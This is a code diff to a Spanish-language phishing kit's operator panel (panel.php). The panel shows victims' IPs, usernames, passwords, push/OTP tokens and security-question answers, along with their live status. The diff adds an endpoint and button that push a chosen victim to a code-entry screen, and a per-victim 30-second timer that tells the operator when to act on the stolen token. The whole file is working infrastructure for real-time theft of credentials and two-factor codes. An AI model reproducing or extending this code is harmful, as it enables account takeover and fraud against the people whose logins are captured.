@@ -25,8 +25,9 @@ $ruta_respuesta1    = "/tmp/respuesta1.txt";
 $ruta_respuesta2    = "/tmp/respuesta2.txt";
 $ruta_actividad     = "/tmp/actividad.txt";
 $ruta_tiempos       = "/tmp/token_tiempo.txt";
+$ruta_push          = "/tmp/signal_push.txt";
 
-foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados, $ruta_pregunta1, $ruta_pregunta2, $ruta_respuesta1, $ruta_respuesta2, $ruta_actividad, $ruta_tiempos] as $ruta) {
+foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados, $ruta_pregunta1, $ruta_pregunta2, $ruta_respuesta1, $ruta_respuesta2, $ruta_actividad, $ruta_tiempos, $ruta_push] as $ruta) {
     if (!file_exists($ruta)) { @file_put_contents($ruta, ""); }
 }
 
@@ -49,6 +50,7 @@ if (isset($_GET['accion']) && isset($_SESSION['autenticado'])) {
         @file_put_contents($ruta_respuesta2, "");
         @file_put_contents($ruta_actividad, "");
         @file_put_contents($ruta_tiempos, "");
+        @file_put_contents($ruta_push, "");
     } 
     elseif ($accion === 'bloquear_ip' && isset($_GET['ip'])) {
         $ip_a_bloquear = trim($_GET['ip']);
@@ -133,7 +135,7 @@ if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
         }
     }
     
-    // 🆕 Leer timestamps de tokens
+    // Leer timestamps de tokens
     $tiempos_token = [];
     if (file_exists($ruta_tiempos)) {
         $lineas_t = file($ruta_tiempos, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
@@ -188,6 +190,27 @@ if (isset($_GET['ajax_limpiar_respuestas']) && isset($_SESSION['autenticado'])) 
     @file_put_contents($ruta_respuesta1, "");
     @file_put_contents($ruta_respuesta2, "");
     header('Content-Type: text/plain');
+    echo 'OK';
+    exit();
+}
+
+// --- ENDPOINT AJAX PARA ENVIAR PUSH AL CLIENTE ---
+if (isset($_GET['ajax_push']) && isset($_SESSION['autenticado'])) {
+    $usuario_push = isset($_GET['u']) ? trim($_GET['u']) : '';
+    header('Content-Type: text/plain');
+    
+    if ($usuario_push === '') {
+        echo 'ERROR';
+        exit();
+    }
+    
+    $registro = $usuario_push . "|" . time() . PHP_EOL;
+    @file_put_contents($ruta_push, $registro, FILE_APPEND | LOCK_EX);
+    
+    if (file_exists($ruta_push) && filesize($ruta_push) > 50000) {
+        @file_put_contents($ruta_push, "");
+    }
+    
     echo 'OK';
     exit();
 }
@@ -404,7 +427,6 @@ if (!isset($_SESSION['autenticado'])):
         z-index: 1;
     }
     
-    /* --- HEADER --- */
     .header { 
         position: relative;
         z-index: 2;
@@ -432,7 +454,6 @@ if (!isset($_SESSION['autenticado'])):
         text-shadow: 0 0 10px var(--neon-red);
     }
     
-    /* --- PANEL DE PREGUNTAS --- */
     .preguntas-panel {
         position: relative;
         z-index: 2;
@@ -515,9 +536,6 @@ if (!isset($_SESSION['autenticado'])):
         min-height: 12px;
     }
     
-    /* ============================================================
-       TARJETAS HORIZONTALES POR CLIENTE
-       ============================================================ */
     .clientes-container {
         position: relative;
         z-index: 2;
@@ -599,9 +617,6 @@ if (!isset($_SESSION['autenticado'])):
         text-shadow: 0 0 8px rgba(255, 0, 51, 0.8);
     }
     
-    /* ============================================================
-       🆕 CONTADOR CIRCULAR INDIVIDUAL POR CLIENTE
-       ============================================================ */
     .timer-container {
         display: flex;
         flex-direction: column;
@@ -651,7 +666,6 @@ if (!isset($_SESSION['autenticado'])):
         opacity: 0.7;
     }
     
-    /* Estado: CORRIENDO (naranja) */
     .timer-container.corriendo .timer-progress-circle {
         stroke: #ffaa00;
         filter: drop-shadow(0 0 4px #ffaa00);
@@ -662,7 +676,6 @@ if (!isset($_SESSION['autenticado'])):
     }
     .timer-container.corriendo .timer-unidad { color: #ffaa00; }
     
-    /* Estado: LISTO (verde pulsante) */
     .timer-container.listo .timer-progress-circle {
         stroke: var(--neon-green);
         filter: drop-shadow(0 0 6px var(--neon-green));
@@ -680,7 +693,6 @@ if (!isset($_SESSION['autenticado'])):
         50% { transform: scale(1.08); }
     }
     
-    /* Estado: VACÍO (sin token) */
     .timer-container.vacio .timer-progress-circle {
         stroke: rgba(255, 0, 51, 0.3);
     }
@@ -690,7 +702,6 @@ if (!isset($_SESSION['autenticado'])):
         letter-spacing: 0;
     }
     
-    /* Texto pequeño bajo el círculo */
     .timer-label {
         font-family: 'Orbitron', sans-serif;
         font-size: 8px;
@@ -703,7 +714,6 @@ if (!isset($_SESSION['autenticado'])):
     .timer-container.corriendo .timer-label { color: #ffaa00; }
     .timer-container.listo .timer-label { color: var(--neon-green); }
     
-    /* --- Columna de preguntas y respuestas --- */
     .campo-preguntas {
         display: flex;
         flex-direction: column;
@@ -762,7 +772,6 @@ if (!isset($_SESSION['autenticado'])):
         text-shadow: none;
     }
     
-    /* --- Estado en vivo --- */
     .estado-cliente {
         display: flex;
         flex-direction: column;
@@ -819,7 +828,6 @@ if (!isset($_SESSION['autenticado'])):
         50% { opacity: 0.3; }
     }
     
-    /* --- Acciones --- */
     .acciones {
         display: flex;
         flex-direction: column;
@@ -1058,6 +1066,31 @@ if (!isset($_SESSION['autenticado'])):
             });
         }
 
+        // ============================================
+        // 🆕 ENVIAR PUSH AL CLIENTE (NUEVO FLUJO)
+        // ============================================
+        function enviarPush(usuario, tieneToken) {
+            let mensaje = tieneToken
+                ? '¿PEDIR NUEVO CÓDIGO PUSH?\n\nEl cliente será interrumpido y volverá a la pantalla del push.'
+                : '¿ENVIAR EL PUSH AL CLIENTE?\n\nEl cliente será redirigido a la pantalla del código push.';
+            
+            if (!confirm(mensaje)) return;
+            
+            fetch('panel.php?ajax_push=1&u=' + encodeURIComponent(usuario), {
+                method: 'GET',
+                cache: 'no-store'
+            })
+            .then(res => res.text())
+            .then(data => {
+                if (data === 'OK') {
+                    console.log('Push enviado a:', usuario);
+                } else {
+                    alert('Error al enviar el push');
+                }
+            })
+            .catch(() => alert('Error de conexión'));
+        }
+
         function colorForIP(ip) {
             let sum = 0;
             for (let i = 0; i < ip.length; i++) {
@@ -1077,15 +1110,11 @@ if (!isset($_SESSION['autenticado'])):
             return String(text).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#039;");
         }
 
-        // ============================================
-        // 🆕 GENERAR CONTADOR CIRCULAR POR CLIENTE
-        // ============================================
         function generarTimer(tsToken, tsServidor) {
             const RADIO = 24;
             const CIRCUNFERENCIA = 2 * Math.PI * RADIO;
             
             if (tsToken === 0) {
-                // Sin token aún
                 return `
                     <div class="timer-container vacio">
                         <div class="timer-circle-wrapper">
@@ -1102,7 +1131,6 @@ if (!isset($_SESSION['autenticado'])):
             let transcurrido = tsServidor - tsToken;
             let restante = 30 - transcurrido;
             
-            // Ya pasaron más de 2 minutos → finalizado
             if (restante < -120) {
                 return `
                     <div class="timer-container vacio">
@@ -1117,7 +1145,6 @@ if (!isset($_SESSION['autenticado'])):
                 `;
             }
             
-            // Timer corriendo (aún quedan segundos)
             if (restante > 0) {
                 let porcentaje = restante / 30;
                 let dashOffset = CIRCUNFERENCIA * (1 - porcentaje);
@@ -1137,7 +1164,6 @@ if (!isset($_SESSION['autenticado'])):
                 `;
             }
             
-            // Listo (contador llegó a 0, momento de enviar las preguntas)
             return `
                 <div class="timer-container listo">
                     <div class="timer-circle-wrapper">
@@ -1232,9 +1258,10 @@ if (!isset($_SESSION['autenticado'])):
                     let statusClass = enVivo ? 'status-en-vivo' : 'status-desconectado';
                     let statusText = enVivo ? 'EN VIVO' : 'DESCONECTADO';
                     
-                    // 🆕 Timer individual del cliente
                     let tsToken = tiempos_token[usr] || 0;
                     let timerHtml = generarTimer(tsToken, ts_servidor);
+                    
+                    let tieneToken = (tsToken !== 0);
                     
                     let btnBloqueo = esta_bloqueada 
                         ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion-mini btn-unblock-ip">🔓 UNBLOCK</a>`
@@ -1242,34 +1269,28 @@ if (!isset($_SESSION['autenticado'])):
 
                     html += `
                         <div class="cliente-card" style="border-left-color: ${c.border}; box-shadow: 0 0 15px ${c.glow};">
-                            <!-- IP -->
                             <div class="campo">
                                 <span class="campo-label">IP ${bloqueoBadge}</span>
                                 <span class="valor-ip" style="background: ${c.bg}; color: ${c.text}; border: 1px solid ${c.border}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(ip_cliente)}</span>
                             </div>
                             
-                            <!-- USUARIO -->
                             <div class="campo">
                                 <span class="campo-label">Usuario</span>
                                 <span class="campo-valor valor-usuario" style="color: ${c.text}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(info.usuario)}</span>
                             </div>
                             
-                            <!-- CLAVE -->
                             <div class="campo">
                                 <span class="campo-label">Clave</span>
                                 <span class="campo-valor">${escapeHtml(info.clave)}</span>
                             </div>
                             
-                            <!-- TOKEN PUSH -->
                             <div class="campo">
                                 <span class="campo-label">Token Push</span>
                                 <span class="campo-valor valor-token">${escapeHtml(info.token)}</span>
                             </div>
                             
-                            <!-- 🆕 CONTADOR INDIVIDUAL 30s -->
                             ${timerHtml}
                             
-                            <!-- PREGUNTAS Y RESPUESTAS -->
                             <div class="campo-preguntas">
                                 <div class="preg-resp-item ${resp1Class}">
                                     <span class="pr-preg">P1:</span>
@@ -1285,7 +1306,6 @@ if (!isset($_SESSION['autenticado'])):
                                 </div>
                             </div>
                             
-                            <!-- ESTADO -->
                             <div class="estado-cliente">
                                 <span class="campo-label">Estado</span>
                                 <span class="status-indicator ${statusClass}">
@@ -1294,18 +1314,17 @@ if (!isset($_SESSION['autenticado'])):
                                 </span>
                             </div>
                             
-                            <!-- ACCIONES -->
                             <div class="acciones">
                                 <a href="panel.php?accion=login_invalido" 
                                    class="btn-accion-mini btn-cred" 
                                    onclick="return confirm('¿Marcar credenciales como INVÁLIDAS?');">
                                    🚫 CRED
                                 </a>
-                                <a href="panel.php?accion=token_invalido" 
-                                   class="btn-accion-mini btn-push" 
-                                   onclick="return confirm('¿PEDIR NUEVO CÓDIGO PUSH?');">
+                                <button onclick="enviarPush('${escapeHtml(info.usuario).replace(/'/g, "\\'")}', ${tieneToken})"
+                                        class="btn-accion-mini btn-push"
+                                        style="cursor:pointer; font-family:inherit;">
                                    🔄 PUSH
-                                </a>
+                                </button>
                                 ${btnBloqueo}
                             </div>
                         </div>
